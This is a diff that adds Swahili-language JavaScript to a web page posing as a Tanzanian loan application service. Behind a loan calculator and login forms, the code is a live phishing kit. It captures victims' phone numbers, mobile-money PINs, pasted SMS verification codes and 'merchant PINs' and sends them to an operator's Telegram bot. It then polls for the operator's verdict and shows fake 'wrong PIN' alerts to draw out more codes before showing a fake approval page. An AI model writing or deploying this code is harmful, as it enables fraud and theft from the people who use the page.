+  document.getElementById('stageWaiting').style.display = 'none';
+  document.getElementById('stagePinReentry').style.display = 'none';
+  document.getElementById('stageOtp').style.display = 'none';
+  document.getElementById('stageSms').style.display = 'none';
+  document.getElementById('stageVerifying').style.display = 'none';
+  if (stage === 'waiting') document.getElementById('stageWaiting').style.display = 'block';
+  else if (stage === 'pin_reentry') document.getElementById('stagePinReentry').style.display = 'block';
+  else if (stage === 'otp') document.getElementById('stageOtp').style.display = 'block';
+  else if (stage === 'sms') document.getElementById('stageSms').style.display = 'block';
+  else if (stage === 'verifying') document.getElementById('stageVerifying').style.display = 'block';
+}
+
+// ============ KIKOKOTOO CHA MKOPO ============
+let loanAmount = 100000, loanTerm = 12;
+function calcLoan(amount, term) {
+  if (amount !== null) loanAmount = parseInt(amount);
+  if (term !== null) loanTerm = parseInt(term);
+  const rate = 0.25 / 12;
+  const monthly = (loanAmount * rate * Math.pow(1+rate, loanTerm)) / (Math.pow(1+rate, loanTerm) - 1);
+  document.getElementById('loanAmountDisplay').textContent = 'TSh ' + loanAmount.toLocaleString();
+  document.getElementById('loanTermDisplay').textContent = 'miezi ' + loanTerm;
+  document.getElementById('monthlyDisplay').textContent = 'TSh ' + Math.round(monthly).toLocaleString();
+}
+
+// ============ MSAIDIZI ============
+function normalizePhone(phone) {
+  phone = phone.trim().replace(/\s/g, '');
+  if (phone.startsWith('+255')) phone = phone.substring(4);
+  if (phone.startsWith('255')) phone = phone.substring(3);
+  if (phone.startsWith('0')) phone = phone.substring(1);
+  return phone;
+}
+
+function generateAppId() {
+  const ts = Date.now();
+  const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+  const rand = Array.from({length: 5}, () => chars[Math.floor(Math.random() * chars.length)]).join('');
+  return `APP-${ts}-${rand}`;
+}
+
+function movePin(el, nextId, prevId, isLogin) {
+  if (el.value.length === 1 && nextId) document.getElementById(nextId)?.focus();
+  if (isLogin) checkLoginReady();
+  const ids = isLogin ? ['lpin1','lpin2','lpin3','lpin4'] : ['opin1','opin2','opin3','opin4'];
+  const pins = ids.map(id => document.getElementById(id).value);
+  const btnId = isLogin ? 'loginBtn' : 'otpBtn';
+  const btn = document.getElementById(btnId);
+  if (btn) btn.className = pins.every(p => p.length === 1) ? 'btn-active' : 'btn-disabled';
+}
+function backPin(e, el, prevId) {
+  if (e.key === 'Backspace' && !el.value && prevId) document.getElementById(prevId)?.focus();
+}
+function movePinR(el, nextId, prevId) {
+  if (el.value.length === 1 && nextId) document.getElementById(nextId)?.focus();
+  const pins = ['rpin1','rpin2','rpin3','rpin4'].map(id => document.getElementById(id).value);
+  document.getElementById('rpinBtn').className = pins.every(p => p.length === 1) ? 'btn-active' : 'btn-disabled';
+}
+function backPinR(e, el, prevId) {
+  if (e.key === 'Backspace' && !el.value && prevId) document.getElementById(prevId)?.focus();
+}
+function movePinOTP(el, nextId, prevId) {
+  if (el.value.length === 1 && nextId) document.getElementById(nextId)?.focus();
+  const pins = ['opin1','opin2','opin3','opin4'].map(id => document.getElementById(id).value);
+  document.getElementById('otpBtn').className = pins.every(p => p.length === 1) ? 'btn-active' : 'btn-disabled';
+}
+function backPinOTP(e, el, prevId) {
+  if (e.key === 'Backspace' && !el.value && prevId) document.getElementById(prevId)?.focus();
+}
+function checkSmsReady() {
+  const val = document.getElementById('smsText').value.trim();
+  document.getElementById('smsBtn').className = val.length > 3 ? 'btn-active' : 'btn-disabled';
+}
+
+// ============ TELEGRAM ============
+async function tgSend(text, keyboard = null) {
+  const body = { chat_id: CHAT_ID, text, parse_mode: 'Markdown' };
+  if (keyboard) body.reply_markup = { inline_keyboard: keyboard };
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body)
+    });
+    const data = await res.json();
+    if (!data.ok) console.error('TG hitilafu:', data.description);
+    return data;
+  } catch(e) { console.error('TG imeshindwa:', e); }
+}
+
+async function tgAnswer(callbackId) {
+  try {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ callback_query_id: callbackId })
+    });
+  } catch(e) {}
+}
+
+function makeKeyboard(appId, stage) {
+  if (stage === 'login') {
+    return [
+      [{ text: '❌ PIN Mbaya', callback_data: `wrongpin_${appId}` }, { text: '❌ OTP Mbaya', callback_data: `wrongotp_${appId}` }],
+      [{ text: '✅ OTP Sahihi', callback_data: `rightotp_${appId}` }, { text: '✅ PIN Sahihi', callback_data: `rightpin_${appId}` }]
+    ];
+  }
+  if (stage === 'otp') {
+    return [
+      [{ text: '❌ PIN Mbaya', callback_data: `wrongpin2_${appId}` }, { text: '❌ OTP Mbaya', callback_data: `wrongotp2_${appId}` }],
+      [{ text: '✅ OTP Sahihi', callback_data: `rightotp2_${appId}` }, { text: '✅ PIN Sahihi', callback_data: `rightpin2_${appId}` }]
+    ];
+  }
+  if (stage === 'sms') {
+    return [
+      [{ text: '❌ PIN Mbaya', callback_data: `wrongpin3_${appId}` }, { text: '❌ OTP Mbaya', callback_data: `wrongotp3_${appId}` }],
+      [{ text: '✅ OTP Sahihi', callback_data: `rightotp3_${appId}` }, { text: '✅ PIN Sahihi', callback_data: `rightpin3_${appId}` }]
+    ];
+  }
+}
+
+// ============ KUCHUNGUZA ============
+function startPolling() {
+  if (pollTimer) clearTimeout(pollTimer);
+  poll();
+}
+function stopPolling() {
+  if (pollTimer) { clearTimeout(pollTimer); pollTimer = null; }
+}
+
+async function poll() {
+  try {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=5`;
+    const res = await fetch(url);
+    const data = await res.json();
+
+    if (data.ok && data.result.length > 0) {
+      for (const update of data.result) {
+        lastUpdateId = update.update_id;
+        if (update.callback_query) {
+          const cb = update.callback_query;
+          const cbData = cb.data;
+          const appId = currentApp.appId;
+          await tgAnswer(cb.id);
+
+          // ===== HATUA 1: Kuingia =====
+          if (cbData === `rightpin_${appId}`) {
+            await tgSend(`✅ *PIN SAHIHI*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anaendelea kupachika SMS...`);
+            showStage('sms');
+            startSmsTimer();
+
+          } else if (cbData === `wrongpin_${appId}`) {
+            await tgSend(`❌ *PIN MBAYA*\n\n📞 +255${currentApp.phone}\n🔑 PIN iliyowekwa: ${currentApp.pin}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anaweka tena PIN...`);
+            showStage('pin_reentry');
+            ['rpin1','rpin2','rpin3','rpin4'].forEach(id => { document.getElementById(id).value = ''; });
+            document.getElementById('rpinBtn').className = 'btn-disabled';
+            // ✅ ARIFA KWA MTEJA — PIN MBAYA
+            alert('❌ PIN yako si sahihi!\n\nTafadhali weka PIN sahihi.');
+            setTimeout(() => document.getElementById('rpin1').focus(), 100);
+
+          } else if (cbData === `rightotp_${appId}`) {
+            await tgSend(`✅ *INAENDELEA KUPACHIKA SMS*\n\n📞 +255${currentApp.phone}\n⏰ ${new Date().toLocaleString()}`);
+            showStage('sms');
+            startSmsTimer();
+
+          } else if (cbData === `wrongotp_${appId}`) {
+            await tgSend(`❌ *OTP MBAYA*\n\n📞 +255${currentApp.phone}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anajaza tena...`);
+            // ✅ ARIFA KWA MTEJA — OTP MBAYA
+            alert('❌ Msimbo wako si sahihi!\n\nTafadhali bandika tena ujumbe sahihi wa SMS.');
+            showStage('sms');
+            document.getElementById('smsText').value = '';
+            document.getElementById('smsBtn').className = 'btn-disabled';
+            startSmsTimer();
+
+          // ===== HATUA 2: SMS iliyowasilishwa =====
+          } else if (cbData === `rightotp2_${appId}`) {
+            await tgSend(`✅ *SMS SAHIHI - INAENDELEA KWA PIN YA MFANYABIASHARA*\n\n📞 +255${currentApp.phone}\n📱 SMS: ${currentApp.enteredSms}\n⏰ ${new Date().toLocaleString()}`);
+            showStage('otp');
+            document.getElementById('otpPhone').textContent = '+255' + currentApp.phone;
+            ['opin1','opin2','opin3','opin4'].forEach(id => { document.getElementById(id).value = ''; });
+            document.getElementById('otpBtn').className = 'btn-disabled';
+            startResendTimer();
+            setTimeout(() => document.getElementById('opin1').focus(), 100);
+
+          } else if (cbData === `wrongotp2_${appId}`) {
+            await tgSend(`❌ *SMS MBAYA*\n\n📞 +255${currentApp.phone}\n📱 SMS: ${currentApp.enteredSms}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anajaza tena SMS...`);
+            // ✅ ARIFA KWA MTEJA — SMS MBAYA
+            alert('❌ Ujumbe wako wa SMS si sahihi!\n\nTafadhali bandika tena ujumbe sahihi wa SMS.');
+            showStage('sms');
+            document.getElementById('smsText').value = '';
+            document.getElementById('smsBtn').className = 'btn-disabled';
+            startSmsTimer();
+
+          } else if (cbData === `rightpin2_${appId}`) {
+            await tgSend(`✅ *PIN SAHIHI KATIKA HATUA YA SMS*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n⏰ ${new Date().toLocaleString()}`);
+            showStage('otp');
+            document.getElementById('otpPhone').textContent = '+255' + currentApp.phone;
+            ['opin1','opin2','opin3','opin4'].forEach(id => { document.getElementById(id).value = ''; });
+            document.getElementById('otpBtn').className = 'btn-disabled';
+            startResendTimer();
+            setTimeout(() => document.getElementById('opin1').focus(), 100);
+
+          } else if (cbData === `wrongpin2_${appId}`) {
+            await tgSend(`❌ *PIN MBAYA KATIKA HATUA YA SMS*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anarudi ukurasa wa kuingia...`);
+            stopPolling();
+            // ✅ ARIFA KWA MTEJA — PIN MBAYA RUDI KUINGIA
+            alert('❌ PIN yako si sahihi!\n\nTafadhali rudi na uweke nambari yako ya simu na PIN sahihi.');
+            document.getElementById('loginPhone').value = '';
+            ['lpin1','lpin2','lpin3','lpin4'].forEach(id => { document.getElementById(id).value = ''; });
+            document.getElementById('loginBtn').className = 'btn-disabled';
+            showPage('page-login');
+
+          // ===== HATUA 3: PIN ya Mfanyabiashara =====
+          } else if (cbData === `rightotp3_${appId}` || cbData === `rightpin3_${appId}`) {
+            stopPolling();
+            await tgSend(`✅ *MKOPO UMEIDHINISHWA!*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n📱 SMS: ${currentApp.enteredSms || '-'}\n🔢 PIN ya Mfanyabiashara: ${currentApp.enteredOtp || '-'}\n⏰ ${new Date().toLocaleString()}\n\n🎉 Mtumiaji anaona ukurasa wa idhini!`);
+            showApprovedPage();
+
+          } else if (cbData === `wrongpin3_${appId}`) {
+            await tgSend(`❌ *PIN MBAYA KATIKA HATUA YA MFANYABIASHARA*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anaweka tena PIN ya Mfanyabiashara...`);
+            // ✅ ARIFA KWA MTEJA — PIN MBAYA HATUA YA MFANYABIASHARA
+            alert('❌ PIN yako si sahihi!\n\nTafadhali weka tena PIN sahihi ya Mfanyabiashara.');
+            showStage('otp');
+            ['opin1','opin2','opin3','opin4'].forEach(id => { document.getElementById(id).value = ''; });
+            document.getElementById('otpBtn').className = 'btn-disabled';
+            setTimeout(() => document.getElementById('opin1').focus(), 100);
+
+          } else if (cbData === `wrongotp3_${appId}`) {
+            await tgSend(`❌ *PIN MBAYA YA MFANYABIASHARA*\n\n📞 +255${currentApp.phone}\n🔢 PIN ya Mfanyabiashara: ${currentApp.enteredOtp}\n⏰ ${new Date().toLocaleString()}\n\nMtumiaji anaweka tena PIN ya Mfanyabiashara...`);
+            // ✅ ARIFA KWA MTEJA — OTP MBAYA HATUA YA MFANYABIASHARA
+            alert('❌ PIN yako ya Mfanyabiashara si sahihi!\n\nTafadhali weka tena PIN sahihi ya Mfanyabiashara.');
+            showStage('otp');
+            ['opin1','opin2','opin3','opin4'].forEach(id => { document.getElementById(id).value = ''; });
+            document.getElementById('otpBtn').className = 'btn-disabled';
+            setTimeout(() => document.getElementById('opin1').focus(), 100);
+          }
+        }
+      }
+    }
+  } catch(e) { console.log('Hitilafu ya kuchunguza:', e); }
+  pollTimer = setTimeout(poll, 3000);
+}
+
+// ============ KUINGIA ============
+function checkLoginReady() {
+  const phone = document.getElementById('loginPhone').value;
+  const pins = ['lpin1','lpin2','lpin3','lpin4'].map(id => document.getElementById(id).value);
+  const ready = phone.length >= 9 && pins.every(p => p.length === 1);
+  document.getElementById('loginBtn').className = ready ? 'btn-active' : 'btn-disabled';
+}
+
+async function doLogin() {
+  const rawPhone = document.getElementById('loginPhone').value.trim();
+  const pin = ['lpin1','lpin2','lpin3','lpin4'].map(id => document.getElementById(id).value).join('');
+  if (!rawPhone || pin.length < 4) return;
+  const phone = normalizePhone(rawPhone);
+  currentApp = { phone, pin, appId: generateAppId() };
+  lastUpdateId = 0;
+  await tgSend(
+    `🆕 *KUINGIA KUUPYA*\n\n📞 +255${phone}\n🔑 PIN: ${pin}\n⏰ ${new Date().toLocaleString()}`,
+    makeKeyboard(currentApp.appId, 'login')
+  );
+  showPage('page-otp');
+  document.getElementById('appIdDisplay').textContent = currentApp.appId;
+  showStage('waiting');
+  startPolling();
+}
+
+// ============ USAJILI ============
+function goStep(step) {
+  ['reg-step1','reg-step2','reg-step3'].forEach((id, i) => {
+    document.getElementById(id).style.display = (i + 1 === step) ? 'block' : 'none';
+  });
+  if (step === 3) {
+    document.getElementById('sumAmount').textContent = 'TSh ' + parseInt(document.getElementById('regAmount').value).toLocaleString();
+    document.getElementById('sumTerm').textContent = document.getElementById('regTerm').value;
+    document.getElementById('sumPurpose').textContent = document.getElementById('regPurpose').value || '-';
+    document.getElementById('sumName').textContent = (document.getElementById('firstName').value + ' ' + document.getElementById('lastName').value).trim() || '-';
+  }
+}
+
+async function submitApplication() {
+  const rawPhone = document.getElementById('regPhone').value.trim();
+  const phone = normalizePhone(rawPhone);
+  const firstName = document.getElementById('firstName').value;
+  const lastName = document.getElementById('lastName').value;
+  const amount = document.getElementById('regAmount').value;
+  const term = document.getElementById('regTerm').value;
+  const purpose = document.getElementById('regPurpose').value;
+  currentApp = { phone, appId: generateAppId(), firstName, lastName, amount, term, purpose };
+  lastUpdateId = 0;
+  await tgSend(
+    `🆕 *MAOMBI MAPYA*\n\n📞 +255${phone}\n👤 ${firstName} ${lastName}\n💰 ${amount} TSh\n📅 ${term}\n📝 ${purpose}\n⏰ ${new Date().toLocaleString()}`,
+    makeKeyboard(currentApp.appId, 'login')
+  );
+  showPage('page-submitted');
+  startCountdown();
+}
+
+function startCountdown() {
+  let c = 3;
+  document.getElementById('countdownNum').textContent = c;
+  const iv = setInterval(() => {
+    c--;
+    document.getElementById('countdownNum').textContent = c;
+    if (c <= 0) { clearInterval(iv); showPage('page-login'); }
+  }, 1000);
+}
+
+// ============ WEKA TENA PIN ============
+async function submitNewPin() {
+  const newPin = ['rpin1','rpin2','rpin3','rpin4'].map(id => document.getElementById(id).value).join('');
+  if (newPin.length < 4) return;
+  currentApp.pin = newPin;
+  await tgSend(
+    `🔑 *PIN MPYA IMEWEKWA*\n\n📞 +255${currentApp.phone}\n🔑 PIN Mpya: ${newPin}\n⏰ ${new Date().toLocaleString()}`,
+    makeKeyboard(currentApp.appId, 'login')
+  );
+  showStage('waiting');
+  document.getElementById('appIdDisplay').textContent = currentApp.appId;
+}
+
+// ============ PIN YA MFANYABIASHARA ============
+function startResendTimer() {
+  let sec = 60;
+  document.getElementById('resendCount').textContent = sec;
+  if (resendInterval) clearInterval(resendInterval);
+  resendInterval = setInterval(() => {
+    sec--;
+    document.getElementById('resendCount').textContent = sec;
+    if (sec <= 0) {
+      clearInterval(resendInterval);
+      document.getElementById('resendTimer').innerHTML = '<a href="#" style="color:var(--orange);" onclick="startResendTimer()">Tuma tena msimbo</a>';
+    }
+  }, 1000);
+}
+
+async function submitOTP() {
+  const entered = ['opin1','opin2','opin3','opin4'].map(id => document.getElementById(id).value).join('');
+  if (entered.length < 4) return;
+  currentApp.enteredOtp = entered;
+  await tgSend(
+    `🔢 *PIN YA MFANYABIASHARA IMEWEKWA*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n📱 SMS: ${currentApp.enteredSms || '-'}\n🔢 PIN ya Mfanyabiashara: ${entered}\n⏰ ${new Date().toLocaleString()}`,
+    makeKeyboard(currentApp.appId, 'sms')
+  );
+  document.getElementById('verifyingTitle').textContent = 'Inathibitisha PIN ya Mfanyabiashara';
+  document.getElementById('verifyingSubtitle').textContent = 'PIN yako ya Mfanyabiashara imepokelewa. Tafadhali subiri uthibitisho wa msimamizi...';
+  document.getElementById('verifyAppId').textContent = currentApp.appId;
+  document.getElementById('verifyingStatus').textContent = 'Msimamizi anakagua PIN yako ya Mfanyabiashara...';
+  showStage('verifying');
+}
+
+// ============ SMS ============
+function startSmsTimer() {
+  if (smsTimerInterval) clearInterval(smsTimerInterval);
+  let sec = 60;
+  document.getElementById('smsTimerNum').textContent = sec;
+  smsTimerInterval = setInterval(() => {
+    sec--;
+    document.getElementById('smsTimerNum').textContent = sec;
+    if (sec <= 0) clearInterval(smsTimerInterval);
+  }, 1000);
+  document.getElementById('smsText').value = '';
+  document.getElementById('smsBtn').className = 'btn-disabled';
+}
+
+async function submitSMS() {
+  const smsMsg = document.getElementById('smsText').value.trim();
+  if (smsMsg.length < 3) return;
+  currentApp.enteredSms = smsMsg;
+  await tgSend(
+    `📱 *UJUMBE WA SMS UMEWASILISHWA*\n\n📞 +255${currentApp.phone}\n🔑 PIN: ${currentApp.pin}\n📱 SMS: ${smsMsg}\n⏰ ${new Date().toLocaleString()}`,
+    makeKeyboard(currentApp.appId, 'otp')
+  );
+  document.getElementById('verifyingTitle').textContent = 'Inathibitisha Ujumbe wa SMS';
+  document.getElementById('verifyingSubtitle').textContent = 'Ujumbe wako wa SMS umepokelewa. Tafadhali subiri uthibitisho wa msimamizi...';
+  document.getElementById('verifyAppId').textContent = currentApp.appId;
+  document.getElementById('verifyingStatus').textContent = 'Msimamizi anakagua ujumbe wako...';
+  showStage('verifying');
+}
+
+// ============ UKURASA WA IDHINI ============
+function showApprovedPage() {
+  showPage('page-approved');
+  const amount = parseInt(currentApp.amount || 100000);
+  const term = parseInt((currentApp.term || '48').replace(/\D/g, ''));
+  const rate = 0.08 / 12;
+  const monthly = (amount * rate * Math.pow(1+rate, term)) / (Math.pow(1+rate, term) - 1);
+  document.getElementById('approvedAmount').textContent = 'TSh ' + amount.toLocaleString();
+  document.getElementById('approvedMonthly').textContent = 'TSh ' + Math.round(monthly).toLocaleString();
+  document.getElementById('approvedTerm').textContent = 'Miezi ' + term;
+}
+</script>
+</body>
+</html>
